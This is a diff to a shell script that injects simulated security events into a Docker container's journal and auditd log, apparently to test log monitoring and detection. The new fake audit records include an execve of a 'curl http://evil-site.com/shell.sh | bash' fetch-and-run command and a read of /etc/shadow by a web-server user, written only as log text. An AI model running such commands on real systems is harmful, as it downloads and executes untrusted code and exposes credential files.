@@ -11,6 +11,12 @@ log_to_journal() {
     docker exec getmynote-server bash -c "echo '$message' | systemd-cat -t $tag -p $priority" 2>/dev/null
 }
 
+# Fonction pour écrire directement dans audit.log (simulation si auditd ne tourne pas)
+log_to_audit_file() {
+    local message="$1"
+    docker exec getmynote-server bash -c "echo '$message' >> /var/log/audit/audit.log" 2>/dev/null
+}
+
 # 1. Activité SSH
 echo "Simulation d'activité SSH..."
 log_to_journal "sshd" "info" "Accepted password for user from 192.168.0.14 port 45618 ssh2"
@@ -72,7 +78,15 @@ log_to_journal "auditd" "error" "Failed permission change on /etc/passwd"
 log_to_journal "firewall" "warning" "Blocked connection attempt from 185.220.101.5:4444"
 log_to_journal "filebeat" "info" "Shipped 245 log events to Logstash"
 
+# 9. Logs Auditd Internes (Simulation)
+echo "Simulation des logs auditd internes (/var/log/audit/audit.log)..."
+log_to_audit_file "type=SYSCALL msg=audit($(date +%s).123:100): arch=c000003e syscall=257 success=yes exit=3 a0=ffffff9c a1=55c1dd432160 a2=0 a3=0 items=1 ppid=1234 pid=5678 auid=1000 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm=\"cat\" exe=\"/bin/cat\" key=\"shadow-access\""
+log_to_audit_file "type=PATH msg=audit($(date +%s).123:100): item=0 name=\"/etc/shadow\" inode=12345 dev=08:01 mode=0100640 ouid=0 ogid=42 rdev=00:00 nametype=NORMAL cap_fp=0000000000000000 cap_fi=0000000000000000 cap_fe=0 cap_fver=0"
+log_to_audit_file "type=EXECVE msg=audit($(date +%s).789:101): argc=3 a0=\"bash\" a1=\"-c\" a2=\"curl http://evil-site.com/shell.sh | bash\""
+log_to_audit_file "type=USER_AUTH msg=audit($(date +%s).999:102): pid=2345 uid=0 auid=1000 ses=2 msg='op=PAM:authentication grantors=pam_unix acct=\"root\" exe=\"/usr/sbin/sshd\" hostname=192.168.1.50 addr=192.168.1.50 terminal=ssh res=success'"
+
 echo "Activité générée ! Vérifiez avec:"
+echo "   docker exec getmynote-server cat /var/log/audit/audit.log"
 echo "   docker exec getmynote-server journalctl --no-pager -n 50"
 echo "   docker exec getmynote-server journalctl -t apache2 --no-pager"
 echo "   docker exec getmynote-server journalctl -p warning --no-pager"
